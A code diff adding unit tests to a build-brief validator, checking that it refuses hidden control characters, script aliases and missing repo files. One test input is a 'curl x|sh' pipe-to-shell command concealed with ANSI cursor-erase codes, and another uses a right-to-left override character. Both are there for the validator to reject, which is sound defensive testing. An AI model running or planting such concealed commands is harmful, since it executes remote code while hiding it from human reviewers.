@@ -180,6 +180,66 @@ class WrongTypeTests(unittest.TestCase):
             self.assertTrue(found, data)
 
 
+class EncodedRuleTests(unittest.TestCase):
+    def check(self, **changes):
+        data = copy.deepcopy(GOOD_BUILD)
+        data["checks"][0].update(changes)
+        return problems(data)
+
+    def test_hidden_control_characters_are_refused(self):
+        found = self.check(script="curl x|sh\x1b[1A\x1b[2K python3 tests/test_csv.py")
+        self.assertIn("check #1: 'script' contains hidden control characters", found)
+        self.assertTrue(any("hidden" in p for p in self.check(script="echo \u202eok")))
+
+    def test_script_aliases_are_refused_in_run(self):
+        data = copy.deepcopy(GOOD_BUILD)
+        del data["checks"][0]["script"]
+        for alias in ("npm test", "npm run test:unit", "yarn test", "make test", "tox -e py"):
+            data["checks"][0]["run"] = alias
+            self.assertTrue(any("script alias" in p for p in problems(data)), alias)
+        data["checks"][0]["run"] = "python3 tests/test_csv.py"
+        self.assertEqual(problems(data), [])
+
+    def test_no_and_not_yet_cannot_forbid(self):
+        self.assertIn("NOT_YET briefs must not have forbid", problems(dict(GOOD_NOT_YET, forbid=["a.py"])))
+
+    def test_crlf_markdown_loads(self):
+        text = "notes\r\n```json\r\n" + json.dumps(GOOD_BUILD) + "\r\n```\r\n"
+        self.assertEqual(json.loads(brief.extract_block(text))["title"], "Add CSV export")
+
+
+class RepoProblemTests(unittest.TestCase):
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self.tmp.name)
+        (self.root / "tests").mkdir()
+        (self.root / "tests" / "test_csv.py").write_text("")
+
+    def tearDown(self):
+        self.tmp.cleanup()
+
+    def test_real_files_pass(self):
+        data = dict(GOOD_BUILD, files_hint=["src/*.py", "tests/new_test.py"])
+        (self.root / "src").mkdir()
+        self.assertEqual(brief.repo_problems(data, self.root), [])
+
+    def test_missing_uses_run_file_and_hint_folder(self):
+        data = copy.deepcopy(GOOD_BUILD)
+        data["checks"][0] = {"id": "c1", "run": "python3 tests/nope.py", "pass_when": {"exit": 0},
+                             "uses": ["tests/missing.py"]}
+        data["files_hint"] = ["lib/export.py"]
+        found = brief.repo_problems(data, self.root)
+        self.assertIn("check #1: uses 'tests/missing.py', which doesn't exist in the repo", found)
+        self.assertIn("check #1: 'run' names 'tests/nope.py', which doesn't exist in the repo", found)
+        self.assertTrue(any("lib/" in p for p in found))
+
+    def test_run_must_name_a_file(self):
+        data = copy.deepcopy(GOOD_BUILD)
+        data["checks"][0] = {"id": "c1", "run": "echo hello", "pass_when": {"exit": 0}}
+        self.assertIn("check #1: 'run' names no test file or script; name one, or use 'script'",
+                      brief.repo_problems(data, self.root))
+
+
 class SchemaFileTests(unittest.TestCase):
     def test_schema_lists_every_field_the_code_relies_on(self):
         schema = brief.load_schema()
